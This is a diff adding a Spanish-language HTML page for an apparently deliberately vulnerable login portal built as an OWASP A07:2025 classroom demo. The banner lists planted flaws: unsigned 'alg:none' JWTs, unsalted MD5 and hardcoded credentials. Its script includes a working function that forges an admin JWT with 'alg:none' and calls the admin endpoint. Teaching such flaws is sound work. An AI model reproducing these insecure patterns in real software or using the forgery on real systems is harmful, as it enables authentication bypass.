@@ -1,0 +1,84 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Portal UPS — Versión VULNERABLE (OWASP A07:2025)</title>
+  <style>
+    body { font-family: 'Segoe UI', sans-serif; background: #1a0f12; color: #f5e9ec; margin: 0; padding: 24px; }
+    .container { max-width: 900px; margin: 0 auto; }
+    .banner { background: #991b1b; padding: 16px 20px; border-radius: 10px; margin-bottom: 20px; border-left: 6px solid #fca5a5; }
+    .grid { display: grid; grid-template-columns: 1fr 1fr; gap: 16px; }
+    .card { background: #26161b; border: 1px solid #4c1d24; border-radius: 10px; padding: 18px; }
+    input { width: 100%; padding: 9px; margin: 6px 0 12px; border-radius: 6px; border: 1px solid #5c2830; background: #140b0e; color: #fff; box-sizing: border-box; }
+    button { background: #dc2626; color: #fff; border: none; padding: 9px 14px; border-radius: 6px; cursor: pointer; margin-right: 6px; margin-top: 4px; font-weight: 600; }
+    button.sec { background: #475569; }
+    button.atk { background: #ea580c; }
+    pre { background: #0f0709; padding: 12px; border-radius: 8px; overflow-x: auto; font-size: 12.5px; border: 1px solid #3f1820; min-height: 110px; }
+    h1, h2, h3 { margin-top: 0; }
+    .tag { display: inline-block; background: #7f1d1d; padding: 2px 8px; border-radius: 999px; font-size: 12px; }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <div class="banner">
+      <span class="tag">OWASP A07:2025 — GRUPO 5 (UPS)</span>
+      <h1 style="margin:8px 0 4px;">Portal de Autenticación — VERSIÓN VULNERABLE</h1>
+      <div>Puerto 8080 | JWT sin firma (<code>alg:none</code>), MD5 sin salt, credenciales hardcodeadas, cookies sin HttpOnly/Secure, sin rate-limit.</div>
+    </div>
+    <div class="grid">
+      <div class="card">
+        <h3>1. Inicio de Sesión</h3>
+        <label>Usuario (ej: <code>maria</code> o <code>admin</code>)</label>
+        <input id="user" value="maria" />
+        <label>Contraseña (ej: <code>123456</code>)</label>
+        <input id="pass" type="password" value="123456" />
+        <button onclick="login()">Iniciar Sesión</button>
+        <button class="sec" onclick="logout()">Cerrar Sesión</button>
+      </div>
+      <div class="card">
+        <h3>2. Pruebas y Vector de Ataque</h3>
+        <button class="sec" onclick="callApi('/api/profile')">Ver Perfil (/api/profile)</button>
+        <button class="sec" onclick="callApi('/api/admin/audit')">Panel Admin (/api/admin/audit)</button>
+        <button class="atk" onclick="forgeAdminJwt()">Atacar: Forjar JWT Admin (alg:none)</button>
+        <p style="font-size:12px;color:#fca5a5;">Token actual:</p>
+        <input id="token" placeholder="JWT activo..." />
+      </div>
+    </div>
+    <div class="card" style="margin-top:16px;">
+      <h3>Respuesta del Servidor</h3>
+      <pre id="output">Esperando acción...</pre>
+    </div>
+  </div>
+  <script>
+    function show(title, status, data) {
+      document.getElementById('output').textContent = `[${title}] HTTP ${status}\n` + JSON.stringify(data, null, 2);
+    }
+    async function login() {
+      const r = await fetch('/api/auth/login', {
+        method: 'POST', headers: {'Content-Type':'application/json'},
+        body: JSON.stringify({ username: user.value, password: pass.value })
+      });
+      const d = await r.json();
+      if (d.token) token.value = d.token;
+      show('LOGIN', r.status, d);
+    }
+    async function logout() {
+      const r = await fetch('/api/auth/logout', { method: 'POST' });
+      show('LOGOUT', r.status, await r.json());
+    }
+    async function callApi(url) {
+      const r = await fetch(url, { headers: token.value ? {'Authorization': 'Bearer ' + token.value} : {} });
+      show(url, r.status, await r.json());
+    }
+    function b64url(obj) {
+      return btoa(JSON.stringify(obj)).replace(/=/g,'').replace(/\+/g,'-').replace(/\//g,'_');
+    }
+    async function forgeAdminJwt() {
+      const forged = b64url({alg:'none', typ:'JWT'}) + '.' + b64url({sub:'admin', role:'ADMIN'}) + '.';
+      token.value = forged;
+      await callApi('/api/admin/audit');
+    }
+  </script>
+</body>
+</html>
